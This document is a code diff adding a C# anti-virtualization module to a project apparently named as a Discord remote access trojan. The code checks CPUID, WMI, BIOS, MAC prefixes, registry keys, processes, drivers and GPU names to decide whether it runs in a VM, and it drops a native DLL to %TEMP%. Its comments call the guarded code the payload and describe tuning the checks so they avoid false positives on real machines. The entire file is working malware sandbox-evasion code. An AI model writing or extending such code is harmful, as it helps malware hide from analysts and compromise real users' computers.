@@ -1,0 +1,376 @@
+using System;
+using System.Collections.Generic;
+using System.IO;
+using System.Linq;
+using System.Management;
+using System.Net.NetworkInformation;
+using System.Runtime.InteropServices;
+using System.Text;
+using Microsoft.Win32;
+
+namespace Discord_rat
+{
+    /// <summary>
+    /// Pre-flight virtualization gate. Ported from the anti-virtualization module of
+    /// AdvDebug/AntiCrack-DotNet (MIT) and narrowed to this payload's needs: the AntiDebug and
+    /// AntiInjection modules are deliberately not included.
+    ///
+    /// Verdict: two or more primary checks, or one primary plus the GPU check, mean VM.
+    /// Timing is not used as a trigger — see <see cref="TimingCheck"/>.
+    /// </summary>
+    public static class AntiVm
+    {
+        /// <summary>CPU reports the hypervisor-present bit (CPUID.1:ECX[31]).</summary>
+        public static bool CpuidHypervisorBit() { return Cpu.HypervisorBit(); }
+
+        /// <summary>CPUID.40000000h returns a known hypervisor vendor signature.</summary>
+        public static bool CpuidHypervisorSignature() { return Cpu.HypervisorSignature(); }
+
+        /// <summary>WMI system manufacturer or model names a hypervisor product.</summary>
+        public static bool WmiManufacturer()
+        {
+            string[] bad = { "vmware", "virtualbox", "virtual machine", "hyper-v", "kvm", "qemu", "parallels", "xen", "bochs" };
+            using (ManagementObjectSearcher searcher = new ManagementObjectSearcher(
+                "SELECT Manufacturer, Model FROM Win32_ComputerSystem"))
+            {
+                foreach (ManagementObject system in searcher.Get())
+                {
+                    using (system)
+                    {
+                        string combined = (Convert.ToString(system["Manufacturer"]) + " " +
+                                           Convert.ToString(system["Model"])).ToLowerInvariant();
+                        if (bad.Any(token => combined.Contains(token))) return true;
+                    }
+                }
+            }
+            return false;
+        }
+
+        /// <summary>WMI BIOS vendor or serial is a known virtual BIOS.</summary>
+        public static bool WmiBios()
+        {
+            string[] badVendors = { "vmware", "virtualbox", "seabios", "bochs", "innotek", "xen", "qemu", "parallels" };
+            using (ManagementObjectSearcher searcher = new ManagementObjectSearcher(
+                "SELECT Manufacturer, SerialNumber FROM Win32_BIOS"))
+            {
+                foreach (ManagementObject bios in searcher.Get())
+                {
+                    using (bios)
+                    {
+                        string manufacturer = Convert.ToString(bios["Manufacturer"]).ToLowerInvariant();
+                        string serial = Convert.ToString(bios["SerialNumber"]);
+                        if (badVendors.Any(token => manufacturer.Contains(token))) return true;
+                        if (serial == "0") return true;
+                        if (serial.StartsWith("VMware-", StringComparison.OrdinalIgnoreCase)) return true;
+                        if (serial.StartsWith("VBOX-", StringComparison.OrdinalIgnoreCase)) return true;
+                    }
+                }
+            }
+            return false;
+        }
+
+        /// <summary>
+        /// An up network adapter uses a MAC prefix assigned to a hypervisor. Host-only
+        /// adapters installed by VMware Workstation or VirtualBox on a physical machine share
+        /// those prefixes, so they are excluded by description: a guest NIC presents as
+        /// E1000, VMXNET3, virtio or similar, never as "VMware Virtual Ethernet Adapter".
+        /// </summary>
+        public static bool MacOui()
+        {
+            byte[][] virtualOuis =
+            {
+                new byte[] { 0x00, 0x0C, 0x29 }, // VMware
+                new byte[] { 0x00, 0x50, 0x56 }, // VMware
+                new byte[] { 0x00, 0x05, 0x69 }, // VMware
+                new byte[] { 0x08, 0x00, 0x27 }, // VirtualBox
+                new byte[] { 0x0A, 0x00, 0x27 }, // VirtualBox
+                new byte[] { 0x00, 0x15, 0x5D }, // Hyper-V
+                new byte[] { 0x52, 0x54, 0x00 }, // QEMU / KVM
+                new byte[] { 0x00, 0x16, 0x3E }  // Xen
+            };
+            foreach (NetworkInterface adapter in NetworkInterface.GetAllNetworkInterfaces())
+            {
+                if (adapter.OperationalStatus != OperationalStatus.Up) continue;
+                string description = adapter.Description ?? string.Empty;
+                if (description.IndexOf("VMware Virtual Ethernet Adapter", StringComparison.OrdinalIgnoreCase) >= 0) continue;
+                if (description.IndexOf("VirtualBox Host-Only", StringComparison.OrdinalIgnoreCase) >= 0) continue;
+                if (description.IndexOf("Hyper-V Virtual Ethernet Adapter", StringComparison.OrdinalIgnoreCase) >= 0) continue;
+                byte[] address = adapter.GetPhysicalAddress().GetAddressBytes();
+                if (address.Length < 3) continue;
+                foreach (byte[] oui in virtualOuis)
+                {
+                    if (address[0] == oui[0] && address[1] == oui[1] && address[2] == oui[2]) return true;
+                }
+            }
+            return false;
+        }
+
+        /// <summary>
+        /// A guest-integration registry key exists. vmci, vmdebug and vmx86 are deliberately
+        /// absent from this list: VMware Workstation installs them on the host as well, and
+        /// they were the source of a false positive on a physical test box.
+        /// </summary>
+        public static bool RegistryKeys()
+        {
+            string[] keys =
+            {
+                @"SOFTWARE\VMware, Inc.\VMware Tools",
+                @"SOFTWARE\Oracle\VirtualBox Guest Additions",
+                @"SYSTEM\CurrentControlSet\Services\VBoxService",
+                @"SYSTEM\CurrentControlSet\Services\VBoxGuest",
+                @"SOFTWARE\Microsoft\Virtual Machine\Guest\Parameters"
+            };
+            foreach (string key in keys)
+            {
+                using (RegistryKey open = Registry.LocalMachine.OpenSubKey(key))
+                {
+                    if (open != null) return true;
+                }
+            }
+            return false;
+        }
+
+        /// <summary>A guest-agent process is running.</summary>
+        public static bool VmProcesses()
+        {
+            string[] known =
+            {
+                "vmtoolsd", "vmwaretray", "vmwareuser",
+                "vboxservice", "vboxtray",
+                "qemu-ga", "qga",
+                "prl_tools", "prl_cc",
+                "xenservice", "xenguestagent"
+            };
+            HashSet<string> running = new HashSet<string>(StringComparer.OrdinalIgnoreCase);
+            foreach (System.Diagnostics.Process process in System.Diagnostics.Process.GetProcesses())
+            {
+                using (process)
+                {
+                    running.Add(process.ProcessName);
+                }
+            }
+            return known.Any(name => running.Contains(name));
+        }
+
+        /// <summary>
+        /// A guest driver file exists under System32\drivers. VMware Workstation installs
+        /// vmci.sys, vmhgfs.sys, vmmouse.sys and vmrawdsk.sys on the host too, so only the
+        /// VirtualBox guest drivers are treated as evidence; the VMware drivers were a false
+        /// positive on a physical test box.
+        /// </summary>
+        public static bool VmDriverFiles()
+        {
+            string[] files =
+            {
+                @"C:\Windows\System32\drivers\vboxguest.sys",
+                @"C:\Windows\System32\drivers\VBoxMouse.sys",
+                @"C:\Windows\System32\drivers\VBoxSF.sys"
+            };
+            return files.Any(File.Exists);
+        }
+
+        /// <summary>
+        /// Timing side channel. Not implemented as a trigger on purpose: a calibrated
+        /// RDTSC/CPUID delta needs a bare-metal baseline per CPU family, and a wrong baseline
+        /// flags old or thermally throttled laptops. Always false, and never counts towards
+        /// the verdict. AUDIT.md records the removal.
+        /// </summary>
+        public static bool TimingCheck()
+        {
+            return false;
+        }
+
+        /// <summary>A display adapter is a virtual GPU, or reports an impossible small VRAM.</summary>
+        public static bool GpuAdapter()
+        {
+            string[] virtualGpus =
+            {
+                "VMware SVGA", "VirtualBox", "Microsoft Basic Render Driver",
+                "Hyper-V Video", "Red Hat QXL", "QEMU"
+            };
+            using (ManagementObjectSearcher searcher = new ManagementObjectSearcher(
+                "SELECT Name, AdapterRAM FROM Win32_VideoController"))
+            {
+                foreach (ManagementObject adapter in searcher.Get())
+                {
+                    using (adapter)
+                    {
+                        string name = Convert.ToString(adapter["Name"]);
+                        if (virtualGpus.Any(token => name.IndexOf(token, StringComparison.OrdinalIgnoreCase) >= 0))
+                        {
+                            return true;
+                        }
+                        long vram = 0;
+                        try
+                        {
+                            vram = Convert.ToInt64(adapter["AdapterRAM"] ?? 0);
+                        }
+                        catch (Exception)
+                        {
+                            vram = 0;
+                        }
+                        if (vram > 0 && vram < 32L * 1024 * 1024) return true;
+                    }
+                }
+            }
+            return false;
+        }
+
+        /// <summary>
+        /// Runs every check and returns the verdict. A check that throws counts as no-hit;
+        /// the gate must not crash on a locked-down WMI provider.
+        /// </summary>
+        public static bool IsVirtualized(out string reason)
+        {
+            List<string> hits = PrimaryHits();
+            reason = null;
+            if (hits.Count >= 2)
+            {
+                reason = string.Join(", ", hits);
+                return true;
+            }
+            if (hits.Count == 1)
+            {
+                if (Safe(GpuAdapter) || Safe(TimingCheck))
+                {
+                    reason = hits[0] + ", GPU";
+                    return true;
+                }
+            }
+            return false;
+        }
+
+        /// <summary>
+        /// Every primary check that hit, in evaluation order. The order is the order of the
+        /// table in AUDIT.md, so the reason string is stable across runs.
+        /// </summary>
+        public static List<string> PrimaryHits()
+        {
+            List<string> hits = new List<string>();
+            if (Safe(CpuidHypervisorBit)) hits.Add("CPUID hypervisor bit");
+            if (Safe(CpuidHypervisorSignature)) hits.Add("CPUID hypervisor signature");
+            if (Safe(WmiManufacturer)) hits.Add("WMI manufacturer/model");
+            if (Safe(WmiBios)) hits.Add("WMI BIOS");
+            if (Safe(MacOui)) hits.Add("MAC OUI");
+            if (Safe(RegistryKeys)) hits.Add("registry key");
+            if (Safe(VmProcesses)) hits.Add("VM process");
+            if (Safe(VmDriverFiles)) hits.Add("VM driver file");
+            return hits;
+        }
+
+        private static bool Safe(Func<bool> check)
+        {
+            try
+            {
+                return check();
+            }
+            catch (Exception)
+            {
+                return false;
+            }
+        }
+
+        /// <summary>
+        /// CPUID access. .NET Framework 4.6.1 has no managed CPUID, so the reads go through a
+        /// five-line native shim (native/cpuid_x64.c or cpuid_x86.c) that ships as an embedded
+        /// resource and is extracted to %TEMP% on first use.
+        ///
+        /// When the shim is not present at build time — a local build without cl.exe — the
+        /// CPUID_NATIVE constant is not defined, the two CPUID checks report false, and the
+        /// gate runs the remaining eight checks. That is the documented Option B fallback.
+        /// </summary>
+        private static class Cpu
+        {
+#if CPUID_NATIVE
+            private static readonly object Gate = new object();
+            private static bool extracted;
+            private static string shimPath;
+#endif
+
+            public static bool HypervisorBit()
+            {
+#if CPUID_NATIVE
+                int eax, ebx, ecx, edx;
+                if (!Cpuid(1, 0, out eax, out ebx, out ecx, out edx)) return false;
+                return ((ecx >> 31) & 1) == 1;
+#else
+                return false;
+#endif
+            }
+
+            public static bool HypervisorSignature()
+            {
+#if CPUID_NATIVE
+                string[] signatures =
+                {
+                    "VMwareVMware", "VBoxVBoxVBox", "Microsoft Hv",
+                    "KVMKVMKVM", "XenVMMXenVMM", "prl hyperv", "ACRNACRNACRN"
+                };
+                int eax, ebx, ecx, edx;
+                if (!Cpuid(0x40000000, 0, out eax, out ebx, out ecx, out edx)) return false;
+                byte[] bytes = new byte[12];
+                BitConverter.GetBytes(ebx).CopyTo(bytes, 0);
+                BitConverter.GetBytes(ecx).CopyTo(bytes, 4);
+                BitConverter.GetBytes(edx).CopyTo(bytes, 8);
+                string signature = Encoding.ASCII.GetString(bytes).TrimEnd('\0');
+                return signatures.Any(known => signature.StartsWith(known, StringComparison.Ordinal));
+#else
+                return false;
+#endif
+            }
+
+#if CPUID_NATIVE
+            [DllImport("cpuid.dll", CallingConvention = CallingConvention.Cdecl)]
+            private static extern void NativeCpuid(int leaf, int subleaf,
+                out int eax, out int ebx, out int ecx, out int edx);
+
+            private static bool Cpuid(int leaf, int subleaf, out int eax, out int ebx, out int ecx, out int edx)
+            {
+                eax = ebx = ecx = edx = 0;
+                try
+                {
+                    EnsureShim();
+                    NativeCpuid(leaf, subleaf, out eax, out ebx, out ecx, out edx);
+                    return true;
+                }
+                catch (Exception)
+                {
+                    return false;
+                }
+            }
+
+            /// <summary>
+            /// Extracts the embedded shim next to the payload. A native dependency cannot be
+            /// DllImported from inside the assembly, so it has to hit disk once.
+            /// </summary>
+            private static void EnsureShim()
+            {
+                if (extracted) return;
+                lock (Gate)
+                {
+                    if (extracted) return;
+                    string target = Path.Combine(Path.GetTempPath(), "cpuid_" +
+                        System.Diagnostics.Process.GetCurrentProcess().Id + ".dll");
+                    using (Stream resource = typeof(AntiVm).Assembly.GetManifestResourceStream("cpuid.dll"))
+                    {
+                        if (resource == null)
+                        {
+                            throw new InvalidOperationException("cpuid.dll resource missing");
+                        }
+                        using (FileStream file = new FileStream(target, FileMode.Create, FileAccess.Write, FileShare.Read))
+                        {
+                            resource.CopyTo(file);
+                        }
+                    }
+                    shimPath = target;
+                    SetDllDirectory(Path.GetDirectoryName(target));
+                    extracted = true;
+                }
+            }
+
+            [DllImport("kernel32.dll", CharSet = CharSet.Unicode, SetLastError = true)]
+            private static extern bool SetDllDirectory(string path);
+#endif
+        }
+    }
+}
